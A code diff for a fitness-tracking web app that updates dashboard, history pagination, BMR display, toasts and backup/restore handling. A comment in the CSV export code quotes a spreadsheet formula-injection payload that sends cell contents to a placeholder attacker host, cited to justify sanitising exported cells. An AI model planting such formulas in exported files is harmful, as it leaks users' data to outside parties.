@@ -11,9 +11,11 @@ import { exPhotoURL, exThumbHTML } from './modal.js';
 import { exRowsHTML, exListHTML, sessionBriefHTML, sessionFactsHTML, sessionStatsHTML, fitNoteHTML, fitToday, forLogger, saveSession, easyOfferHTML, muscleTileHTML, recoveryNow, weekNow } from './session-view.js';
 import { estMinutes } from '../engine/session-fit.js';
 import { freshSplit, byFreshness } from '../engine/recovery.js';
-import { photoLayer, pageHeader, toast, sheet } from './ui.js';
-import { keepCardHTML, keepCopy, backupNudgeHTML } from './vault.js';
+import { photoLayer, pageHeader, toast, sheet, sure } from './ui.js';
+import { keepCardHTML, keepCopy, backupNudgeHTML, putRoutes } from './vault.js';
+import { cleanRoute } from '../engine/past.js';
 import { nextSession } from './programs.js';
+import { coachTodayHTML } from './coach.js';
 import { reviewNudgeHTML } from './review.js';
 import { requestNotifyPermission, setting, ALARMS, canRingSilent, applyAudioSettings, ring, hush, cue, speak } from './feedback.js';
 
@@ -87,6 +89,7 @@ export function renderDashboard() {
 <div class="dash">
   <div class="dash-main">
     ${easyOfferHTML()}${_todayCardHTML()}
+    ${coachTodayHTML()}
     ${backupNudgeHTML() || reviewNudgeHTML()}
     ${p500DashCardHTML()}
     ${rankWidgetHTML()}
@@ -428,7 +431,7 @@ export function renderSchedule() {
       <div class="day-head">
         <div>
           <div class="day-name" >${s.day}</div>
-          ${isToday ? '<div style="font-size:11px;font-family:var(--ff-mono);color:var(--fire);">Today</div>' : ''}
+          ${isToday ? '<div style="font-size:12px;font-family:var(--ff-mono);color:var(--fire);">Today</div>' : ''}
         </div>
         <span class="day-type">${s.type[0].toUpperCase() + s.type.slice(1)}</span>
       </div>
@@ -630,6 +633,9 @@ ${program.cardioPrescriptions?.length ? `
 // ── WORKOUT HISTORY · CARDIO ──
 // These were one page called "Log" under a tab called "Cardio", which opened
 // on strength sessions.
+let _histN = 40;
+window.historyMore = () => { const y = window.scrollY; _histN += 50; window.refreshCurrentPage?.(); window.scrollTo({ top: y, behavior: 'instant' }); };
+window.historyClear = async () => { const n = state.workoutLog.length; if (await sure(`Delete all ${n} workout${n === 1 ? '' : 's'} from your history? This cannot be undone.`)) window.clearWorkoutLog(); };
 export function renderHistory() {
   const { workoutLog } = state;
   return `
@@ -655,9 +661,10 @@ function renderSessionsTab(workoutLog) {
 
   return `
 <div class="card list-card">
-  ${workoutLog.map((l) => logRowHTML(l, true)).join('')}
+  ${workoutLog.slice(0, _histN).map((l) => logRowHTML(l, true)).join('')}
 </div>
-<button class="quiet-danger" onclick="if(confirm('Delete all ${workoutLog.length} workouts from your history? This cannot be undone.')) { clearWorkoutLog(); }">Clear workout history</button>`;
+${workoutLog.length > _histN ? `<button class="btn btn-secondary w100" style="margin-top:12px" onclick="historyMore()">Show ${Math.min(50, workoutLog.length - _histN)} more</button>` : ''}
+<button class="quiet-danger" onclick="historyClear()">Clear workout history</button>`;
 }
 
 // ── SETTINGS ──
@@ -675,7 +682,7 @@ function _goalsHTML(profile) {
 <div class="goal-edit" id="goal-edit">
   <div class="label" id="goal-edit-l">Goals (pick any)</div>
   <div class="seg" role="group" aria-labelledby="goal-edit-l">${GOAL_OPTIONS.map((o) => `<button class="seg-btn ${goals.includes(o.id) ? 'active' : ''}" data-goal="${o.id}" aria-pressed="${goals.includes(o.id)}" onclick="toggleGoal('${o.id}')">${o.label}</button>`).join('')}</div>
-  <p class="goal-note">${goalNotes(goals, profile.level).join('; ').replace(/^./, (c) => c.toUpperCase())}.</p>
+  <p class="goal-note">${goalNotes(goals, profile.level, profile).join('; ').replace(/^./, (c) => c.toUpperCase())}.</p>
   ${stale || broken ? `<div class="goal-stale"><p>${why} Updating them picks new exercises. Your schedule, week and history stay.</p><button class="btn btn-secondary" onclick="rebuildForGoals()">Update my workouts</button></div>` : ''}
 </div>`;
 }
@@ -884,7 +891,7 @@ ${_soundCardHTML()}
     </div>
   </div>
   <button class="btn btn-fire" onclick="saveBMR()">Calculate &amp; Save BMR/TDEE</button>
-  ${profile?.tdee ? `<div class="muted fs12" style="margin-top:8px">Current: BMR ${profile.bmr} kcal · TDEE ${profile.tdee} kcal</div>` : ''}
+  ${profile?.tdee ? `<div class="muted fs12" style="margin-top:8px">${profile.bmr ? `Burned at rest: ${profile.bmr.toLocaleString()} kcal. ` : ''}Burned in a day: ${profile.tdee.toLocaleString()} kcal</div>` : ''}
 </div>
 
 <div class="alert alert-neutral">
@@ -1019,11 +1026,11 @@ window.saveBMR = () => {
   const weight   = wRaw ? Math.round(toStoredWeight(wRaw)) : 0;
 
   if (!ft || !age || !sex || !activity || !weight) {
-    alert('Please fill in height, bodyweight, age, sex, and activity level.');
+    toast('Please fill in height, bodyweight, age, sex, and activity level', { type: 'danger' });
     return;
   }
   if (weight < 60 || weight > 700 || age < 13 || age > 100 || ft < 3 || ft > 8 || inches < 0 || inches > 11) {
-    alert('Those numbers look off — check height, bodyweight and age.');
+    toast('Those numbers look off — check height, bodyweight and age', { type: 'danger' });
     return;
   }
 
@@ -1032,7 +1039,7 @@ window.saveBMR = () => {
   const tmpProfile = { ...state.profile, ...patches };
   const bmr  = calcBMR(tmpProfile);
   const tdee = calcTDEE(bmr, activity);
-  const macros = state.profile ? calcMacros(tdee, goalsOf(state.profile), weight) : null;
+  const macros = state.profile ? calcMacros(tdee, goalsOf(state.profile), weight, { ...state.profile, weight }) : null;
 
   updateProfile({ ...patches, bmr, tdee, ...(macros || {}) });
 
@@ -1107,7 +1114,7 @@ window.exportCSV = (type) => {
     },
   };
   const rows = exporters[type]?.();
-  if (!rows || rows.length <= 1) { alert('No data to export yet.'); return; }
+  if (!rows || rows.length <= 1) { toast('No data to export yet', { type: 'danger' }); return; }
   // Quoting is not enough on its own: Excel and Sheets still evaluate a cell
   // whose text begins with =, +, - or @, so an exported note of
   // `=HYPERLINK("http://evil/?"&A1)` runs when the file is opened. Prefixing a
@@ -1142,7 +1149,7 @@ const BACKUP_KEYS = [
   // writes — so restoring a backup silently dropped the whole fasting history,
   // any fast in progress, HIIT progress and the Overload rotation.
   'fastingLog', 'activeFast', 'hiitState', 'overloadState',
-  'exPrefs', 'exNotes', 'savedWorkouts', 'recoveryAdj', 'myPlans', 'easyWeek',
+  'exPrefs', 'exNotes', 'savedWorkouts', 'recoveryAdj', 'myPlans', 'easyWeek', 'gear', 'coach',
 ];
 function sanitizeBackup(parsed) {
   const out = {};
@@ -1171,7 +1178,9 @@ window.restoreText = async (text) => {
   // in store.js then catches anything an older build left in storage.
   const safe = JSON.stringify(sanitizeBackup(parsed));
   await keepCopy('restore');
+  const routes = (Array.isArray(parsed.routes) ? parsed.routes : []).slice(0, 3000).map((x) => ({ id: Number(x?.id), date: String(x?.date || '').slice(0, 40), route: cleanRoute(x?.route) })).filter((x) => Number.isFinite(x.id) && x.route);
   try { localStorage.setItem('fitness_forge_v1', safe); } catch { return toast('There is not enough room to restore that.', { type: 'danger' }); }
+  await putRoutes(routes);
   window.location.reload();
 };
 window.importData = (evt) => {
